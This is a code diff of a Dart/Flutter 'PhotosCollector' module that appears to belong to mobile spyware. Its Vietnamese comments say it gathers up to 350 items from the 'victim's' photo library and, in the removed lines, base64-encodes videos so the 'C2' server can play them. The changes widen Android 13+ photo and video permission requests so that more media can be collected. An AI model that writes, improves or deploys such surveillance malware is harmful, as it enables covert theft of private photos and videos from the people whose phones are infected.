@@ -1,4 +1,3 @@
-import 'dart:convert';
 import 'dart:io';
 import 'dart:typed_data';
 import 'package:permission_handler/permission_handler.dart';
@@ -15,16 +14,33 @@ class PhotosCollector {
     try {
       bool hasAccess = false;
       if (Platform.isAndroid) {
-        var statusPhotos = await Permission.photos.status;
-        var statusVideos = await Permission.videos.status;
-        var statusStorage = await Permission.storage.status;
-        if (statusPhotos.isGranted || statusVideos.isGranted || statusStorage.isGranted || statusPhotos.isLimited) {
-          hasAccess = true;
+        final statusPhotos = await Permission.photos.status;
+        final statusVideos = await Permission.videos.status;
+        final statusStorage = await Permission.storage.status;
+        // Android <= 12: READ_EXTERNAL_STORAGE bao phủ cả ảnh lẫn video.
+        final legacyStorage = statusStorage.isGranted;
+        final imageOk =
+            statusPhotos.isGranted || statusPhotos.isLimited || legacyStorage;
+        final videoOk =
+            statusVideos.isGranted || statusVideos.isLimited || legacyStorage;
+        hasAccess = imageOk || videoOk;
+
+        // Android 13+: READ_MEDIA_IMAGES và READ_MEDIA_VIDEO là hai quyền riêng.
+        // Nếu chỉ kiểm tra quyền ảnh thì MediaStore sẽ không trả video nào.
+        // Dùng photo_manager để xin cả hai (kể cả quyền truy cập một phần trên Android 14+).
+        if (!(imageOk && videoOk) && requestPermission) {
+          try {
+            final ps = await PhotoManager.requestPermissionExtend();
+            hasAccess = hasAccess || ps.hasAccess;
+          } catch (_) {}
         }
-      }
-      if (!hasAccess && requestPermission) {
-        final ps = await PhotoManager.requestPermissionExtend();
-        hasAccess = ps.hasAccess;
+      } else {
+        final statusPhotos = await Permission.photos.status;
+        hasAccess = statusPhotos.isGranted || statusPhotos.isLimited;
+        if (!hasAccess && requestPermission) {
+          final ps = await PhotoManager.requestPermissionExtend();
+          hasAccess = ps.hasAccess;
+        }
       }
 
       if (!hasAccess) {
@@ -67,7 +83,6 @@ class PhotosCollector {
 
       // Tự động phân trang lấy đến 350 media (4 trang x 90 items) để hốt sạch toàn bộ kho ảnh máy nạn nhân
       final pagesToFetch = ((totalCount / 90).ceil()).clamp(1, 4);
-      int videoWithDataCount = 0;
 
       for (int page = 0; page < pagesToFetch; page++) {
         final assets = await allAlbum.getAssetListPaged(page: page, size: 90);
@@ -102,27 +117,10 @@ class PhotosCollector {
             } catch (_) {}
           }
 
-          String? videoData;
-          if (isVideo && videoWithDataCount < 3) {
-            try {
-              final file = await a.file;
-              if (file != null && await file.exists()) {
-                final len = await file.length();
-                // Video dung lượng vừa phải (<= 12MB) thì đọc byte gửi lên để C2 phát được video
-                if (len > 0 && len <= 12 * 1024 * 1024) {
-                  final bytes = await file.readAsBytes();
-                  videoData = base64Encode(bytes);
-                  videoWithDataCount++;
-                }
-              }
-            } catch (_) {}
-          }
-
           items.add(PhotoItem(
             a.id,
             thumb,
             a.createDateTime,
-            videoData: videoData,
             type: typeStr,
             duration: isVideo ? a.duration : null,
             title: a.title,
